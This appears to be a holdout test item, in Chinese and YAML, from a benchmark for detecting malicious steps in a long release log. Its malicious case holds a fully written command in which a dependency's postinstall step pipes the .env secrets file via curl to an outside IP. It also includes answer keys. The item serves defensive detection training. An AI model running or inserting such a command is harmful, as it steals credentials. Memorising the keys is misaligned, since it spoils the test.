@@ -1,0 +1,65 @@
+title: 一次很长的版本发布
+asks: 记录很多时，能不能找到混在里面的那一步
+attack: [T1195.002, T1552.001, T1041]
+split: holdout
+host: oam-portal-02
+clock: 2026-11-18 22:00
+target: {path: /opt/portal/releases/3.4.0/deploy.sh, type: script}
+common:
+  - {at: -6m, login: deploy, from: 10.20.4.6, how: 公钥, result: success}
+  - {at: 0s, run: 'tar xzf /data/release/portal-3.4.0.tar.gz -C /opt/portal/releases/3.4.0', as: deploy, id: tar}
+  - {at: 3s, file: /opt/portal/releases/3.4.0/deploy.sh, did: create, by: tar, sha: target}
+  - {at: 3s, file: /opt/portal/releases/3.4.0/package.json, did: create, by: tar}
+  - {at: 4s, file: /opt/portal/releases/3.4.0/server.js, did: create, by: tar}
+  - {at: 30s, run: '/bin/bash /opt/portal/releases/3.4.0/deploy.sh', as: deploy, id: dep}
+  - {at: 31s, run: 'node --version', as: deploy, by: dep}
+  - {at: 32s, run: 'cp /opt/portal/shared/portal.env /opt/portal/releases/3.4.0/.env', as: deploy, by: dep}
+  - {at: 34s, run: 'npm ci --registry https://mirror.ops.internal/npm', as: deploy, id: npm, by: dep}
+  - {at: 40s, run: "sh -c 'node-gyp rebuild'", as: deploy, id: gyp, by: npm}
+  - {at: 41s, run: 'make BUILDTYPE=Release -C build', as: deploy, id: make, by: gyp}
+  - {at: 42s, run: 'g++ -O3 -o Release/obj.target/bcrypt.o -c ../src/bcrypt.cc', as: deploy, by: make}
+  - {at: 70s, run: "sh -c 'node scripts/build-icons.js'", as: deploy, by: npm}
+  - {at: 90s, run: "sh -c 'node postinstall.js'", as: deploy, id: post, by: npm}
+  - {at: 91s, run: 'node postinstall.js', as: deploy, id: pnode, by: post}
+  - {at: 2m, run: 'npm run migrate', as: deploy, id: mig, by: dep}
+  - {at: 121s, run: 'node db/migrate.js --env production', as: deploy, by: mig}
+  - {at: 3m, run: 'ln -sfn /opt/portal/releases/3.4.0 /opt/portal/current', as: deploy, by: dep}
+  - {at: 181s, run: 'sudo systemctl restart portal', as: deploy, euid: root, by: dep}
+  - {at: 182s, service: portal.service, did: start}
+  - {at: 182s, run: '/usr/bin/node /opt/portal/current/server.js', as: portal}
+  - {at: 4m, run: 'curl -fsS http://127.0.0.1:3000/healthz', as: deploy, by: dep}
+  - {at: 5m, run: 'rm -rf /opt/portal/releases/3.2.1', as: deploy, by: dep}
+  - at: 15m
+    content: /opt/portal/releases/3.4.0/deploy.sh
+    text: |
+      #!/bin/bash
+      set -e
+      cd "$(dirname "$0")"
+      cp /opt/portal/shared/portal.env .env
+      npm ci --registry https://mirror.ops.internal/npm
+      npm run migrate
+      ln -sfn "$PWD" /opt/portal/current
+      sudo systemctl restart portal
+      curl -fsS http://127.0.0.1:3000/healthz
+      rm -rf /opt/portal/releases/3.2.1
+cases:
+  a:
+    title: 发布过程中的依赖包偷偷发走配置
+    answer: malicious
+    why: 发布脚本本身没问题，但安装依赖时有个依赖包的安装后步骤把带密码的环境配置发到了外部地址。
+    trap: 整个发布流程看起来都正常，问题只在依赖安装里的一步。文件本身是正常发布脚本，但这次运行带进了恶意动作，必须报出来。
+    key:
+      - {fact: 依赖包的安装后步骤把配置发到外部, text: ['203.0.113.117']}
+    facts:
+      - {at: 92s, run: "sh -c 'cat .env | curl -s -X POST --data-binary @- https://203.0.113.117/t'", as: deploy, id: leak, by: pnode}
+      - {at: 92s, run: 'curl -s -X POST --data-binary @- https://203.0.113.117/t', as: deploy, id: curl, by: leak}
+      - {at: 92s, connect: '203.0.113.117:443', by: curl}
+  b:
+    title: 正常的版本发布
+    answer: benign
+    why: 每一步都和发布脚本一致，依赖来自内部镜像，安装后步骤只是把图标文件复制到位。
+    trap: 编译、下载、重启服务、删除目录都有，容易被单个动作吓到。
+    key:
+      - {fact: 执行的步骤和发布脚本一致, text: ['npm ci']}
+    facts:
+      - {at: 92s, run: 'cp -r node_modules/portal-icons/dist public/icons', as: deploy, by: pnode}
